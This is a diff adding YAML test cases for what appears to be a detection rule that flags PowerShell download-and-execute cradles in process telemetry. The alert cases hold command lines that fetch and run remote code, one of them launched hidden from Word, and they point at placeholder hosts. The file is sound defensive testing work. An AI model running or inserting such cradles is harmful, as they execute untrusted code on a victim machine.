@@ -1,0 +1,21 @@
+cases:
+  - name: IEX of a WebClient download
+    expect: alert
+    count: 1
+    rows:
+      DeviceProcessEvents:
+        - {Timestamp: -40m, ReportId: 8301, DeviceId: d0e1f2a3b4, DeviceName: sales-lt-09, AccountName: rgomez, AccountDomain: contoso, AccountSid: S-1-5-21-1-2-3-1601, FileName: powershell.exe, ProcessCommandLine: "powershell -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.77/a')\"", InitiatingProcessFileName: WINWORD.EXE}
+  - name: irm piped to iex, and a cradle with no URL in sight
+    expect: alert
+    count: 2
+    rows:
+      DeviceProcessEvents:
+        - {Timestamp: -40m, ReportId: 8302, DeviceId: d0e1f2a3b4, FileName: pwsh.exe, ProcessCommandLine: 'pwsh -c "irm https://paste.example/raw/x | iex"'}
+        - {Timestamp: -40m, ReportId: 8303, DeviceId: d0e1f2a3b4, FileName: powershell.exe, ProcessCommandLine: 'powershell -c "$u=$env:U; iex (iwr $u -UseBasicParsing).Content"'}
+  - name: Chocolatey's installer, and downloads saved to disk
+    description: The trusted source is let through; iwr -OutFile alone runs nothing.
+    expect: no_alert
+    rows:
+      DeviceProcessEvents:
+        - {Timestamp: -40m, ReportId: 8304, DeviceId: d0e1f2a3b4, FileName: powershell.exe, ProcessCommandLine: "powershell -c \"iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))\""}
+        - {Timestamp: -40m, ReportId: 8305, DeviceId: d0e1f2a3b4, FileName: powershell.exe, ProcessCommandLine: 'powershell -c iwr https://download.example/tool.zip -OutFile C:\Tools\tool.zip'}
